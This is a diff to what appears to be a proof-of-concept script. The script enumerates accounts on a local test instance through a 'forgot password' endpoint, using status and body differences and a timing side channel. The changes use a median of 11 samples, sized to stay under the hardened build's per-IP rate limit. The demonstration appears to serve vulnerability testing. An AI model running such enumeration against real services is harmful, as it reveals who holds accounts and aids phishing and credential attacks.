@@ -30,6 +30,7 @@ Runs unmodified against a fresh instance (seeded: victim@ / root@corp.example).
 """
 
 import time
+import statistics
 import requests
 
 BASE = "http://127.0.0.1:5000"
@@ -58,13 +59,15 @@ def classify(r):
     return f"other ({r.status_code})"
 
 
-def mean_time(email, n=5):
-    """Average several requests to expose the timing side channel."""
+def mean_time(email, n=11):
+    """Median of several requests (a median shrugs off scheduler spikes that
+    make a 5-sample mean swing by 20%+ on its own). n=11 keeps the whole
+    script under the hardened build's 30/min per-IP cap on this endpoint."""
     samples = []
     for _ in range(n):
         _, dt = forgot(email)
         samples.append(dt)
-    return sum(samples) / len(samples)
+    return statistics.median(samples)
 
 
 def main():
@@ -82,7 +85,7 @@ def main():
         if verdict == "EXISTS":
             found.append(email)
 
-    print("\n[*] Signal 2 - covert timing channel (mean of 5 requests each):")
+    print("\n[*] Signal 2 - covert timing channel (median of 11 requests each):")
     known_email = "victim@corp.example"
     unknown_email = "nobody@nowhere.test"
     t_known = mean_time(known_email)
@@ -91,12 +94,16 @@ def main():
     print(f"    unknown ({unknown_email:<22}) ~ {t_unknown*1000:7.2f} ms")
     ratio = t_known / t_unknown if t_unknown else float("inf")
     print(f"    known/unknown time ratio = {ratio:.2f}x "
-          f"({'known path is slower -> observable' if ratio > 1.1 else 'timing close on this run'})")
+          f"({'known path is slower -> observable' if ratio > 1.5 else 'within noise (<1.5x) on this run'})")
 
     print("\n" + "-" * 68)
-    print("[+] ATTACKER GAIN - confirmed which emails have accounts, unauthenticated:")
-    print(f"    {found}")
-    print("[+] No signup needed; requests look like ordinary 'forgot password' traffic.")
+    if found:
+        print("[+] ATTACKER GAIN - confirmed which emails have accounts, unauthenticated:")
+        print(f"    {found}")
+        print("[+] No signup needed; requests look like ordinary 'forgot password' traffic.")
+    else:
+        print("[-] No account confirmed from status/body. Timing ratio above is the")
+        print("    remaining signal; ~1.0x means no usable timing oracle on this run.")
     print("-" * 68)
 
 
